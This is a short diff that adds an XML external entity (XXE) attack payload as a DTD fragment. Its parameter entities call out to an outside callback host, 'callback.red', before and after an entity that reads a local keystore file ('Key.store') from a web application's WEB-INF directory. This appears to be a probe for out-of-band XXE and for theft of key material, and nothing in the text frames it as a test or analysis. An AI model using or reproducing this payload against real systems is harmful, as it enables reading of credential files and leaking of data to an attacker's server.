@@ -1,0 +1,7 @@
+<!ENTITY % before SYSTEM "http://arh7.callback.red/i030-t3-dtd-before-459239">
+%before;
+<!ENTITY emptyrel "">
+<!ENTITY % f SYSTEM "file:///D:/ezwebapp/webapps/CommonService/WEB-INF/lib/Config/Key.store">
+<!ENTITY frag "%f;">
+<!ENTITY % after SYSTEM "http://arh7.callback.red/i030-t3-dtd-after-459239">
+%after;
